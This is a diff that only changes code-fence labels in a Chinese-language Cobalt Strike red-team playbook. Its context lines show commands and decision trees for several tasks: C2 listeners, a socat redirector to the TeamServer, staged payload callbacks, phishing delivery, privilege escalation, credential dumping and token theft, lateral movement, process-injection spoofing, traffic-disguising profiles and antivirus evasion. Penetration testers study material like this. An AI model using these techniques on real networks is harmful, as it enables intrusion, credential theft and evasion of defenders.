@@ -66,7 +66,7 @@ start.bat
 
 ### Listener 类型选择决策树
 
-```
+```text
 需要创建 Listener？
 ├── 出网环境
 │   ├── HTTP/HTTPS 受限但 DNS 可用 → DNS Beacon（低频保活/备用通道）
@@ -99,7 +99,7 @@ socat TCP4-LISTEN:443,fork TCP4:<TeamServer_IP>:443
 
 ### Staged vs Stageless 选择
 
-```
+```text
 Payload 类型选择：
 ├── Staged（分阶段）→ 体积小（~17KB），适合有大小限制的场景
 │   └── Stager 先执行 → 回连下载 Stage → 内存加载执行
@@ -120,7 +120,7 @@ Payload 类型选择：
 
 ### 投递方式决策
 
-```
+```text
 如何投递到目标？
 ├── 社工钓鱼
 │   ├── 邮件附件 → Office 宏文档 / HTA 文件
@@ -140,7 +140,7 @@ Payload 类型选择：
 
 ### 会话交互基础
 
-```
+```text
 # 进入 Beacon 控制台
 右击会话 → interact
 
@@ -153,7 +153,7 @@ sleep 0         # 交互模式：命令即时执行（OPSEC 风险高）
 
 ### 会话传递
 
-```
+```text
 # 派生新会话到其他 Listener
 spawn <listener_name>
 
@@ -168,7 +168,7 @@ inject <pid> <x86|x64> <listener_name>
 
 ### Pivoting（内网穿透）
 
-```
+```text
 内网不出网主机如何上线？
 ├── SOCKS 代理（正向）
 │   ├── beacon: socks <port>
@@ -188,7 +188,7 @@ inject <pid> <x86|x64> <listener_name>
 
 ### 信息收集
 
-```
+```text
 # 当前环境侦察
 shell whoami /groups          # 当前权限等级
 shell net view /domain        # 当前域
@@ -198,7 +198,7 @@ net dclist                    # 域控列表
 
 ### 提权决策树
 
-```
+```text
 当前权限不足？
 ├── 当前用户是本地管理员组（UAC 中级）
 │   ├── elevate → uac-token-duplication（Win7/Win10 2018.11 前）
@@ -218,7 +218,7 @@ net dclist                    # 域控列表
 
 ### 凭据获取决策树
 
-```
+```text
 需要获取凭据？
 ├── 已是 SYSTEM / 本地管理员
 │   ├── hashdump                    → 导出本地 SAM 哈希
@@ -243,7 +243,7 @@ net dclist                    # 域控列表
 
 ### 横向移动决策树
 
-```
+```sql
 如何移动到目标主机？
 ├── 前提：已获取目标主机的信任凭据
 │   ├── 令牌窃取: ps → steal_token <pid>
@@ -278,7 +278,7 @@ net dclist                    # 域控列表
 
 ### 域内枚举关键命令
 
-```
+```powershell
 # 域管理员发现
 shell net group "domain admins" /domain
 shell net group "enterprise admins" /domain
@@ -300,7 +300,7 @@ powershell Get-NetLocalGroup -Hostname <target>  # 目标本地管理员
 
 **作用：** 自定义 Beacon 通信流量特征，伪装成正常业务流量。
 
-```
+```text
 # Profile 基本结构
 set sleeptime "60000";     # 回连间隔（毫秒）
 set jitter "50";           # 抖动百分比
@@ -334,7 +334,7 @@ http-post {
 
 ### 进程注入 OPSEC
 
-```
+```text
 # 使用 spawnto 避免默认 rundll32.exe
 spawnto x64 %windir%\sysnative\svchost.exe -k netsvcs
 spawnto x86 %windir%\syswow64\svchost.exe -k netsvcs
@@ -345,7 +345,7 @@ ppid <合法进程PID>
 
 ### Arsenal Kit 与免杀策略
 
-```
+```text
 选择适配方案：
 ├── Artifact Kit → 自定义 EXE/DLL 生成模板
 │   └── 生成物落地即被静态查杀时使用
